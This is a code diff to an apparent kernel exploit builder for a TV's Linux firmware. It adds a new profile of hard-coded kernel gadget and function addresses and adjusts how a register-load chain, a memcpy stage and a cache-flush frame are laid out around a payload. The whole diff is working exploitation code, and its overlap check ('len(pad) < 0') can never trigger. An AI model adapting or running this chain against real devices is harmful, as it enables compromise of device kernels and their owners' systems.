@@ -40,6 +40,17 @@ PROFILES = {
         "frame_regs": 10,
         "flush_frame_at_sp": True,
     },
+    "frame2002": {
+        # same TV, kernel from the 2000.2 firmware (Linux 5.4.77, build 2024-02-14)
+        "ldm_ip": 0xC072AA3C,
+        "copy_window": 0xC0373340,
+        "memcpy": 0xC06E3020,
+        "save_r1": 0xC00A689C,
+        "flush_wrapper": 0xC0013938,
+        "coherent": 0xC001E288,
+        "frame_regs": 10,
+        "flush_frame_at_sp": True,
+    },
     "tv": {
         "ldm_ip": 0xC053107C,
         "copy_window": 0xC010A158,
@@ -84,8 +95,11 @@ def build(profile, payload):
         copy_len = full - DEST + len(payload)
     copy_len = (copy_len + 3) & ~3
 
+    # The frame copy_window takes the length from r2 directly; the 4.1.10 one
+    # copies it from r4 into r2 first.
+    len_in_r2 = p.get("frame_regs", 7) == 10
     ldm = words(
-        0x41414141,        # r2 (copy window may overwrite it from r4)
+        copy_len if len_in_r2 else 0x41414141,   # r2
         p["memcpy"],       # r3
         copy_len,          # r4 (legacy) / r2 (frame profile)
         0x42424242,        # r7
@@ -143,7 +157,8 @@ def build(profile, payload):
 
     if at_sp:
         body = ldm + frame1 + store_frame + stage0 + payload
-        pad = b"\x51" * (FAKE_SP + 20 - DEST - len(body))
+        # the wrapper returns through sp, so the frame must sit exactly at FAKE_SP
+        pad = b"\x51" * (FAKE_SP - DEST - len(body))
         if len(pad) < 0:
             raise AssertionError("cave layout overlaps (sp flush frame)")
         out = body + pad + flush_frame
